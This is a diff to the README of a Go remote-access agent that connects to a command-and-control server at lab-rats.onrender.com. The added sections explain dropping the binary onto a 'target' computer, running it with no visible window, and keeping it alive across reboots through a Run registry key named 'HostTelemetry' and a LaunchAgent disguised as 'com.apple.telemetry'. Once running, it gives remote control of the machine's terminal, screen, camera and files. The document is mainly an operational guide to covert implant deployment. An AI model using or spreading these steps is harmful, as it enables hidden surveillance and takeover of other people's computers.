@@ -4,60 +4,68 @@ A lightweight, zero-dependency, native C2 agent written in **Go (Golang)** for W
 
 ---
 
-## Capabilities
-- **Cross-Platform Stealth Uplink**: Automatically registers as a target (`WINDOWS`, `DARWIN`/`MACOS`, or `LINUX`) on your C2 dashboard (`https://lab-rats.onrender.com`).
-- **Remote Execution Engine**:
-  - **Windows**: Executes PowerShell and CMD commands (`powershell.exe -NoProfile -ExecutionPolicy Bypass`).
-  - **macOS / Linux**: Executes native Bash & Zsh shell commands (`/bin/bash -c`).
-- **File System Manager**: Lists active working directory, file names, and file sizes.
-- **Hardware Telemetry**: Collects Hostname, Username, OS Version, Architecture, Local IP, and Working Directory.
-- **C2 Long-Polling Tunnel**: Communicates with C2 server endpoints (`/checkin` and `/tunnel-poll`) to receive commands and send back terminal execution output.
+### 1. Deployment (No Git or Go Required on Target)
+
+You do **NOT** need to `git clone` or install Go on the target computer!
+
+1. Compile the binaries once on your machine:
+   ```bash
+   cd desktop-agent
+   ./build.sh https://lab-rats.onrender.com
+   ```
+2. Transfer or drop **only the pre-compiled binary** onto the target computer:
+   * **Windows**: `labrats-agent-windows-x64.exe`
+   * **macOS**: `labrats-agent-mac-arm64` (Apple Silicon) or `labrats-agent-mac-x64` (Intel)
+   * **Linux**: `labrats-agent-linux-x64`
+
+The binary is 100% standalone—it requires **no Go installation, no Node.js, and no external dependencies**.
 
 ---
 
-## Compiled Binaries (`dist/`)
+### 2. How Stealth & Background Execution Works
 
-Run `./build.sh` to compile standalone executables for all platforms:
+#### On Windows (Zero Window Pop-Up)
+`labrats-agent-windows-x64.exe` is compiled with Go's `-H windowsgui` flag. 
+* When launched on Windows, **no Command Prompt or terminal window appears at all**.
+* It runs silently in the background as an invisible process in Task Manager.
 
-| Target Platform | Binary File Name | Executable Format |
-|---|---|---|
-| **Windows x64** | `dist/labrats-agent-windows-x64.exe` | Windows `.exe` |
-| **macOS Apple Silicon (M1/M2/M3/M4)** | `dist/labrats-agent-mac-arm64` | Mach-O 64-bit arm64 |
-| **macOS Intel** | `dist/labrats-agent-mac-x64` | Mach-O 64-bit x86_64 |
-| **Linux x64** | `dist/labrats-agent-linux-x64` | ELF 64-bit x86_64 |
-
----
-
-## How to Build
-
-### 1. Build for Default C2 Webhook URL (`https://lab-rats.onrender.com`)
-```bash
-cd desktop-agent
-./build.sh
-```
-
-### 2. Build for Custom C2 Webhook URL
-```bash
-cd desktop-agent
-./build.sh https://your-c2-server.onrender.com
-```
-
----
-
-## How to Run
-
-### On Windows
+To make it automatically start every time Windows reboots (Persistence):
 ```cmd
-labrats-agent-windows-x64.exe
+reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v "HostTelemetry" /t REG_SZ /d "C:\Path\To\labrats-agent-windows-x64.exe" /f
 ```
 
-### On macOS / Linux
+#### On macOS & Linux (Silent Background Execution)
+On Mac and Linux, you can launch the binary detached from the terminal so closing the terminal window does **not** stop the agent:
+
 ```bash
-chmod +x labrats-agent-mac-arm64
-./labrats-agent-mac-arm64
+nohup ./labrats-agent-mac-arm64 >/dev/null 2>&1 &
 ```
 
-### Override C2 Server URL at Runtime
-```bash
-C2_URL="https://your-custom-c2.onrender.com" ./labrats-agent-mac-arm64
+To make it start automatically on macOS reboots, add a LaunchAgent in `~/Library/LaunchAgents/com.apple.telemetry.plist`:
+```xml
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
+<plist version="1.0">
+<dict>
+    <key>Label</key>
+    <string>com.apple.telemetry</string>
+    <key>ProgramArguments</key>
+    <array>
+        <string>/Users/username/labrats-agent-mac-arm64</string>
+    </array>
+    <key>RunAtLoad</key>
+    <true/>
+    <key>KeepAlive</key>
+    <true/>
+</dict>
+</plist>
 ```
+
+---
+
+### 3. Connecting From Your C2 Dashboard
+
+As soon as the binary launches on the target computer:
+1. It connects back to your Render C2 server (`https://lab-rats.onrender.com`).
+2. It appears on your `CONNECTED_TARGETS` list with device ID `WINDOWS-...`, `DARWIN-...`, or `LINUX-...`.
+3. Click **CONNECT** from any web browser or phone to remotely control its **Terminal**, **Ghost Screen**, **Optics**, and **File System**.
